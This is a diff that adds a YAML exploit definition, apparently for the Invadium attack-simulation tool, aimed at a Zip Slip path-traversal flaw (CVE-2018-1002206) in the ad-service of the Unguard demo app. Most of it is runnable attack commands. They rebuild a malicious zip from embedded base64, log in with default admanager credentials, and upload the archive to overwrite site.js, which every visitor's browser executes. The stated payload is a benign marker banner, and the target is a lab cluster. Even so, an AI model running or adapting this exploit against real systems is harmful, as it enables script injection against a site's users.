@@ -1,0 +1,138 @@
+id: unguard-zipslip
+name: Unguard Zip Slip
+desc: |
+  Spawns a pod based on a curl image and exploits the Zip Slip
+  (archive path traversal, CVE-2018-1002206 in SharpCompress)
+  vulnerability in the Unguard ad-service (AdService.Pages.UploadAd).
+
+  The /ads/upload endpoint accepts a zip file from a user with the
+  AD_MANAGER role and extracts it into <WebRootPath>/adFolder using
+  SharpCompress WriteToDirectory, which does not sanitize entry names.
+  An archive entry named "../js/site.js" therefore escapes the upload
+  folder and overwrites the ad-service web root file <WebRootPath>/js/site.js.
+  That script is included by the ad-service layout on every page
+  (_Layout.cshtml), so every browser visiting an ad-service page then
+  executes the attacker-controlled payload.
+
+  Steps:
+    1. Rebuild the malicious archive (embedded base64, contains the
+       "../js/site.js" traversal entry plus a benign ad image).
+    2. Log in to the Unguard UI as admanager (AD_MANAGER role) and
+       extract the JWT from the login response.
+    3. Upload the zip to the ad-service POST /ads/upload with the
+       jwt cookie and verify the HTTP response.
+    4. Fetch the ad-service site.js and verify it now contains the
+       UNGUARD-ZIP-SLIP-PWNED marker.
+
+  Every step prints clear [+] / [-] markers, the HTTP status codes and
+  the served site.js content to the invadium logs, so success is directly
+  visible without extra tooling.
+
+  NOTE on Kubernetes deployments (invadium runs exploits as pods): the
+  image tag is pinned (not :latest) on purpose, so kubelet uses the
+  IfNotPresent pull policy and a preloaded image works even if the
+  cluster has no registry access. If the exploit pod is stuck in
+  Pending with "trying and failing to pull image", preload it once, e.g.
+  for a kind cluster: kind load docker-image curlimages/curl:8.11.1 --name invadium
+image: curlimages/curl:8.11.1
+env:
+  - name: AD_SERVICE_ADDRESS
+    value: http://unguard-ad-service.unguard.svc.cluster.local/ad-service
+    desc: |
+      Unguard ad-service base URL including its /ad-service base path.
+      Use the FQDN (<service>.<namespace>.svc.cluster.local) because the
+      exploit pod runs in a different namespace, so the short name does
+      not resolve.
+  - name: FRONTEND_ADDRESS
+    value: http://unguard-frontend.unguard.svc.cluster.local
+    desc: Unguard frontend (UI) base URL (FQDN, see AD_SERVICE_ADDRESS)
+tags:
+  - zip-slip
+  - path-traversal
+  - unguard
+  - kubernetes
+links:
+  - https://github.com/dynatrace-oss/unguard
+  - https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2018-1002206
+  - https://snyk.io/vuln/SNYK-DOTNET-SHARPCOMPRESS-60246
+steps:
+  upload_zip_slip:
+    name: Upload the malicious zip and overwrite site.js
+    desc: |
+      Rebuilds the malicious zip from an embedded base64 payload. The
+      archive contains a benign ad image (kingfisher.jpg) and the
+      path-traversal entry ../js/site.js, whose content is a JavaScript
+      payload with the marker string UNGUARD-ZIP-SLIP-PWNED.
+
+      The step then logs into the Unguard UI as $USERNAME
+      (POST /ui/api/auth/login, a user with the AD_MANAGER role),
+      extracts the JWT from the login response and uploads the archive
+      to the ad-service (POST /ads/upload with the jwt cookie).
+
+      On success SharpCompress extracts ../js/site.js outside the
+      adFolder upload directory, overwriting the original
+      wwwroot/js/site.js. The HTTP status of the upload and a clear
+      [+] / [-] verdict are printed to the invadium logs.
+    commands:
+      - echo "[*] Zip Slip exploit against the Unguard ad-service upload endpoint (/ads/upload)"
+      - echo "[*] Rebuilding the malicious archive - it contains the path-traversal entry ../js/site.js"
+      - echo "UEsDBBQAAAAIADRlkl3W8n6G6wEAABADAAANAAAALi4vanMvc2l0ZS5qc41Sa2vbMBT97l9x8Rg43ew89qC12aCk2SiUrizNBh37IFvXsTpFEtK1nWzsv+86TfaAfphAEhLnnnvOkcYn0er6/er840V6d3mTLq94ufl8vbiIbhsVoFYaoRcBeq+I0MCH1e3y8mIB1CC0TlshobZaooek73tvLY2FfPdwk76F4919GEXUeNuum33pnXKw1Lw4QU1KXnTog9DQtdqgF6XSinagzB68MutWeAlCpgF9pyqMkmUjvJvbjfMYAsw/LdLZZHqaTieT2WzyepRFJ+OosiZYjZm26yT+crT39RE+CIowuw9gWcfRaqcEsJkwPvhMgSlgoIB9QvGoiKLxmHFBlRyTY6f1UXPpbc/kkbRVu0FDGSlizBuI97UD2SGCuIh6ZaTtMyHlomPslQrcH30SD33j51C3piJlDSQj+BEBdMJDKQxDmPB3h8qjIFxoHE5JLFU3KIQDMgtI50RelS1hEgfaaWTq2Fn2ztx5rbYoC7IunxQaa+KtV5KanDN9WnxPWSNu87NhFDE8Y2KAuBTVtzU/q5H5E3n26sXLuqistj7vG060qK2hvOTfANNTt4WNNTY4UWHh2Ksy63w6c9viH5mEW5pzGXsY0nr8c3J8//F4fyUMf2Iqrdxlwjk0ct4oLZOHxqzhJ89fUEsDBBQAAAAIADRlkl3S+jnyJgAAACQAAAAOAAAAa2luZ2Zpc2hlci5qcGfrDPBz5+WS4kpLzE7VTUzRzcxNTE/Vzcsv0U3ULUpNzNHNKkgHAFBLAQIUAxQAAAAIADRlkl3W8n6G6wEAABADAAANAAAAAAAAAAAAAACAAQAAAAAuLi9qcy9zaXRlLmpzUEsBAhQDFAAAAAgANGWSXdL6OfImAAAAJAAAAA4AAAAAAAAAAAAAAIABFgIAAGtpbmdmaXNoZXIuanBnUEsFBgAAAAACAAIAdwAAAGgCAAAAAA==" | base64 -d > /tmp/exploit-ads.zip
+      - echo "[*] Path-traversal entry found inside the rebuilt archive:"
+      - grep -ao "\.\./js/site\.js" /tmp/exploit-ads.zip | sort -u
+      - echo "[*] Logging into the Unguard UI as $USERNAME (needs the AD_MANAGER role)"
+      - >-
+        curl -sS -X POST "$FRONTEND_ADDRESS/ui/api/auth/login" -H "Content-Type: application/json" -d "{\"username\": \"$USERNAME\", \"password\": \"$PASSWORD\"}" > /tmp/login.json
+      - echo "[*] Login response:"
+      - cat /tmp/login.json
+      - echo ""
+      - |
+        jwt=$(grep -o "\"jwt\"[[:space:]]*:[[:space:]]*\"[^\"]*\"" /tmp/login.json | cut -d "\"" -f4)
+        if [ -n "$jwt" ]; then
+          echo "[+] Login OK - JWT extracted and stored in /tmp/jwt.txt"
+          echo "$jwt" > /tmp/jwt.txt
+        else
+          echo "[-] Login failed - no JWT in the login response. Is the $USERNAME user enabled in Unguard?"
+          cat /tmp/login.json
+        fi
+      - |
+        code=$(curl -sS -o /tmp/upload.out -w "%{http_code}" -X POST "$AD_SERVICE_ADDRESS/ads/upload" -H "Cookie: jwt=$(cat /tmp/jwt.txt)" -F "file=@/tmp/exploit-ads.zip")
+        echo "[*] Zip upload to $AD_SERVICE_ADDRESS/ads/upload returned HTTP $code"
+        if [ "$code" = "200" ]; then
+          echo "[+] Upload accepted - SharpCompress extracted the archive and the ../js/site.js entry escaped the adFolder upload directory"
+        else
+          echo "[-] Upload rejected - the ad-service returned HTTP $code. Check the admanager credentials and the AD_SERVICE_ADDRESS env var"
+          cat /tmp/upload.out
+        fi
+    env:
+      - name: USERNAME
+        value: admanager
+        desc: Unguard user with the AD_MANAGER role that is allowed to upload ads
+      - name: PASSWORD
+        value: admanager
+        desc: Password for the admanager user
+  verify_overwrite:
+    name: Verify that site.js was overwritten
+    desc: |
+      Fetches the ad-service site.js (GET /ad-service/js/site.js) and
+      checks whether it now contains the UNGUARD-ZIP-SLIP-PWNED marker
+      of the attacker-controlled payload. Before the exploit this file
+      contains the original periodic-reload script, after a successful
+      Zip Slip it contains the payload, which renames the browser tab
+      title to "PWNED - Zip Slip", logs a console message and shows a
+      red banner on every ad-service page.
+
+      The full served site.js content and a clear [+] / [-] verdict are
+      printed to the invadium logs.
+    commands:
+      - echo "[*] Fetching site.js from the ad-service - before the exploit it contains the original reload script"
+      - curl -sS "$AD_SERVICE_ADDRESS/js/site.js" > /tmp/site.js
+      - echo "=== site.js served by the ad-service after the upload ==="
+      - cat /tmp/site.js
+      - echo ""
+      - |
+        if grep -q "UNGUARD-ZIP-SLIP-PWNED" /tmp/site.js; then
+          echo "[+] ZIP SLIP SUCCESS - the ad-service now serves the attacker-controlled site.js"
+          echo "[+] Every browser visiting an ad-service page executes the payload (red banner, tab title PWNED - Zip Slip, console log)"
+        else
+          echo "[-] ZIP SLIP FAILED - the served site.js does not contain the UNGUARD-ZIP-SLIP-PWNED marker"
+        fi
